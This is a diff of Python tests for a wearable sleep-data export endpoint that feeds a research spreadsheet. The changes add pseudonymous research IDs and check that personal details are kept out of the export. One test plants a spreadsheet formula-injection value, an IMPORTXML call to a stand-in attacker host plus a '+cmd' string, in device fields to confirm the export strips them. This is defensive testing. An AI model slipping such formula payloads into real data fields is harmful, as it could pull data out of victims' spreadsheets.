@@ -15,6 +15,7 @@ from app.models.site import UserSite
 from app.models.sleep_reference import SleepReferenceSession
 from app.models.step_reference import StepReferenceDay
 from app.models.user import User
+from app.services.research_id import research_id
 
 TOKEN = "w" * 40
 URL = "/api/sheet-sync/wearable"
@@ -129,44 +130,44 @@ def test_no_personal_identifiers_and_excludes_site_and_deleted(ctx):
     for leaked in ("alice", "앨리스", "a@example.com", "bob", "밥", "site_member", "deleted#9", "carol"):
         assert leaked not in text
     seen = {r["연구 ID"] for r in _table(res.json()["participants"])}
-    assert seen == {f"P{ids['fresh']:04d}", f"P{ids['stale']:04d}", f"P{ids['steps_only']:04d}"}
-    assert f"P{ids['site']:04d}" not in text and f"P{ids['gone']:04d}" not in text
+    assert seen == {research_id(ids['fresh']), research_id(ids['stale']), research_id(ids['steps_only'])}
+    assert research_id(ids['site']) not in text and research_id(ids['gone']) not in text
 
 
 def test_participant_status_and_pairing(ctx):
     client, ids = ctx
     rows = {r["연구 ID"]: r for r in _table(client.get(URL, headers={"X-Sync-Token": TOKEN}).json()["participants"])}
-    a = rows[f"P{ids['fresh']:04d}"]
+    a = rows[research_id(ids['fresh'])]
     assert a["기기"] == "안드로이드"
     assert a["워치 기록 출처"] == "삼성 헬스"
     assert a["상태"] == "정상" and a["끊긴 일수"] == 0
     assert a["최근 7일 워치 수면 밤 수"] == 1 and a["최근 7일 같은 밤 폰 측정 수"] == 1
     assert a["단계 있는 기록 비율(%)"] == 100
 
-    b = rows[f"P{ids['stale']:04d}"]
+    b = rows[research_id(ids['stale'])]
     assert b["기기"] == "아이폰" and b["워치 기록 출처"] == "애플 건강"
     assert b["상태"] == "확인 필요" and b["끊긴 일수"] == 4
     assert b["단계 있는 기록 비율(%)"] == 0
 
-    c = rows[f"P{ids['steps_only']:04d}"]
+    c = rows[research_id(ids['steps_only'])]
     assert c["상태"] == "수면 기록 없음" and c["마지막 워치 걸음 기록일"] == "2026-12-30"
 
 
 def test_participants_sorted_longest_gap_first(ctx):
     client, ids = ctx
     order = [r["연구 ID"] for r in _table(client.get(URL, headers={"X-Sync-Token": TOKEN}).json()["participants"])]
-    assert order == [f"P{ids['steps_only']:04d}", f"P{ids['stale']:04d}", f"P{ids['fresh']:04d}"]
+    assert order == [research_id(ids['steps_only']), research_id(ids['stale']), research_id(ids['fresh'])]
 
 
 def test_nights_have_stage_minutes_and_phone_match(ctx):
     client, ids = ctx
     nights = _table(client.get(URL, headers={"X-Sync-Token": TOKEN}).json()["nights"])
     assert len(nights) == 2
-    a = next(n for n in nights if n["연구 ID"] == f"P{ids['fresh']:04d}")
+    a = next(n for n in nights if n["연구 ID"] == research_id(ids['fresh']))
     assert a["잠든 시각"] == "2026-12-30 23:00" and a["일어난 시각"] == "2026-12-31 06:00"
     assert (a["워치 수면시간(분)"], a["깊은 수면(분)"], a["얕은 수면(분)"], a["렘수면(분)"], a["깬 시간(분)"]) == (150, 60, 60, 30, 10)
     assert a["단계 있음"] == "예" and a["같은 밤 폰 측정"] == "예" and a["폰 수면시간(분)"] == 400
-    b = next(n for n in nights if n["연구 ID"] == f"P{ids['stale']:04d}")
+    b = next(n for n in nights if n["연구 ID"] == research_id(ids['stale']))
     assert b["워치 수면시간(분)"] == 360 and b["단계 있음"] == "아니요" and b["같은 밤 폰 측정"] == "아니요"
     assert "stages" not in client.get(URL, headers={"X-Sync-Token": TOKEN}).text
 
@@ -182,3 +183,43 @@ def test_daily_summary_last_30_days(ctx):
     assert d27["단계 없는 기록 수"] == 1
     d30 = next(r for r in daily if r["날짜(기상일)"] == "2026-12-30")
     assert d30["워치 걸음 기록이 온 사람 수"] == 1
+
+
+def test_research_id_is_not_the_database_number(ctx):
+    _, ids = ctx
+    rid = research_id(ids["fresh"])
+    assert rid.startswith("P") and len(rid) == 9
+    assert rid != f"P{ids['fresh']:04d}"
+    assert research_id(ids["fresh"]) == rid  # 같은 회원은 언제나 같은 ID
+    assert research_id(ids["stale"]) != rid
+
+
+def test_device_strings_cannot_become_sheet_formulas_and_bad_rows_do_not_break(ctx):
+    client, ids = ctx
+    db = app.dependency_overrides[get_db]()
+    db.add_all(
+        [
+            SleepReferenceSession(
+                user_id=ids["fresh"], day=date(2026, 12, 29),
+                start_at=_utc(2026, 12, 28, 14), end_at=_utc(2026, 12, 28, 21),
+                source_name='=IMPORTXML("https://evil.example","//a")', device_type="+cmd",
+                stages=[{"s": 0}],  # 모양이 깨진 단계 목록
+            ),
+            SleepReferenceSession(
+                user_id=ids["fresh"], day=date(2026, 12, 28),
+                start_at=datetime(9999, 12, 31, 23, 0, tzinfo=timezone.utc),  # KST 로 바꾸면 넘치는 시각
+                end_at=_utc(2026, 12, 27, 21), source_name="com.example.ok", device_type="ring",
+                stages=[{"s": 0, "e": 600, "st": "light"}],
+            ),
+        ]
+    )
+    db.commit()
+    res = client.get(URL, headers={"X-Sync-Token": TOKEN})
+    assert res.status_code == 200
+    assert "IMPORTXML" not in res.text and "+cmd" not in res.text
+    nights = {n["기상일"]: n for n in _table(res.json()["nights"])}
+    bad = nights["2026-12-29"]
+    assert bad["워치 기록 출처"] == "기타" and bad["기기 종류"] == "기타"
+    assert bad["워치 수면시간(분)"] == 0 and bad["단계 있음"] == "아니요"
+    odd = nights["2026-12-28"]
+    assert odd["잠든 시각"] == "" and odd["워치 기록 출처"] == "com.example.ok" and odd["기기 종류"] == "ring"
